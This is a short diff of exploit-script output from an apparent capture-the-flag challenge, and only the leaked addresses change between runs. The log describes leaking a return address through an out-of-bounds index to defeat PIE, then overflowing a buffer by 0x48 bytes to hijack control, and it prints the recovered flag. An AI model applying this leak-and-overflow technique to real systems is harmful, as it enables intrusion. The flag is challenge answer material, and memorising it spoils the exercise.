@@ -1,8 +1,8 @@
     protections: arch=amd64 RELRO=Full canary=False NX=True PIE=True
     return site in main (offset): 0x1471
 [*] items[] is at rbp-0x20, the return address at rbp+8: index (0x20 + 8) / 8 = 5
-    leaked: 0x5565bfadf471
-    PIE base: 0x5565bfade000
+    leaked: 0x5629154f5471
+    PIE base: 0x5629154f4000
 [*] buf at rbp-0x40: 0x48 bytes to the return address; ret keeps the stack 16-byte aligned for printf
     output: b'FLAG{one_leak_defeats_pie}\n\n'
 [+] FLAG: FLAG{one_leak_defeats_pie}
